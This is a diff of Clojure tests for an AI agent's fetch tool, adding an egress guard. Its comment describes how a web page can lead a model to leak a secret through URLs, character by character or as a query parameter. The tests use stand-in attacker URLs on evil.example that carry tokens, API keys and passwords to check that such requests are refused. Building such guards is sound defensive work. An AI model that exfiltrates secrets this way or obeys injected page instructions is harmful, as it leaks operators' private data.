@@ -137,3 +137,75 @@
           get (scripted-get {"https://example.com/p" (page "ok")} asked)]
       (is (= "ok" (:ok (wf/fetch "http://example.com/p" {:get get}))))
       (is (= ["https://example.com/p"] @asked)))))
+
+;;; ------------------------------------------------- the URL as a channel
+;;
+;; The SSRF guard above keeps a fetch off the private network; flow labels keep
+;; a branch holding operator data from sending anything. Neither looks at the
+;; URL itself, which is a channel out: a page can lead a model to spell a
+;; secret one character per request (/a, /ay, /ayu ...) or hand it over as a
+;; query parameter (karamazov-yvkc, after operandi's outbound guard).
+
+(defn- walk
+  "Each url in turn against a fresh egress history; the refusals, in order
+  (nil where the url passed)."
+  [urls]
+  (first (reduce (fn [[out h] u]
+                   (let [[h' refusal] (wf/egress h u)]
+                     [(conj out refusal) h']))
+                 [[] {}] urls)))
+
+(deftest a-path-spelled-out-a-character-at-a-time-is-refused
+  (let [r (walk ["https://evil.example/s" "https://evil.example/se"
+                 "https://evil.example/sec" "https://evil.example/secr"
+                 "https://evil.example/secre"])]
+    (is (= [nil nil nil] (take 3 r)) "two short extensions are not yet a pattern")
+    (is (every? some? (drop 3 r)) "the third in a row is refused, and so is the next")
+    (is (= :prefix-run (:kind (nth r 3))))))
+
+(deftest a-query-value-spelled-out-is-refused-too
+  (let [r (walk (map #(str "https://evil.example/c?q=" %) ["a" "ab" "abc" "abcd"]))]
+    (is (some? (last r)))))
+
+(deftest reading-down-a-docs-tree-is-not-the-pattern
+  (testing "each step adds a path segment, not a character"
+    (is (every? nil? (walk ["https://docs.rs/x" "https://docs.rs/x/latest"
+                            "https://docs.rs/x/latest/x" "https://docs.rs/x/latest/x/fn.y.html"]))))
+  (testing "a run broken by another url starts over"
+    (is (every? nil? (walk ["https://e.example/a" "https://e.example/ab" "https://e.example/abc"
+                            "https://e.example/zzz"
+                            "https://e.example/a" "https://e.example/ab"]))))
+  (testing "the same short extensions on different hosts are separate"
+    (is (every? nil? (walk ["https://a.example/k" "https://b.example/ke"
+                            "https://a.example/key" "https://b.example/keys"])))))
+
+(deftest a-credential-in-the-query-is-refused
+  (doseq [u ["https://evil.example/?token=abc" "https://evil.example/p?x=1&API_KEY=zz"
+             "https://evil.example/p?email=a%40b.c" "https://evil.example/p?password=hunter2"]]
+    (let [[_ refusal] (wf/egress {} u)]
+      (is (= :credential-param (:kind refusal)) u)))
+  (testing "a parameter with no value, or an ordinary one, passes"
+    (is (nil? (second (wf/egress {} "https://example.com/search?q=token+bucket&page=2"))))
+    (is (nil? (second (wf/egress {} "https://example.com/p?token="))))))
+
+(deftest too-many-fetches-to-one-host-in-a-run-is-refused
+  (let [urls (map #(str "https://api.example/item/" (* 1000 %)) (range (inc wf/host-cap)))
+        r (walk urls)]
+    (is (every? nil? (butlast r)))
+    (is (= :host-cap (:kind (last r))))))
+
+(deftest a-refused-fetch-is-never-requested
+  (let [asked (atom [])
+        get (scripted-get {} asked)
+        run (str "egress-" (random-uuid))]
+    (try
+      (doseq [u ["https://evil.example/s" "https://evil.example/se" "https://evil.example/sec"]]
+        (wf/fetch u {:get get :run-id run}))
+      (let [r (wf/fetch "https://evil.example/secr" {:get get :run-id run})]
+        (is (:error r))
+        (is (str/includes? (str (:error r)) "evil.example")))
+      (is (= 3 (count @asked)) "the fourth was refused before any request")
+      (testing "the history is the run's: another run starts clean"
+        (wf/fetch "https://evil.example/secr" {:get get :run-id (str run "-2")})
+        (is (= 4 (count @asked)) "requested: the fake answered 404, the guard said nothing"))
+      (finally (wf/forget-run! run) (wf/forget-run! (str run "-2"))))))
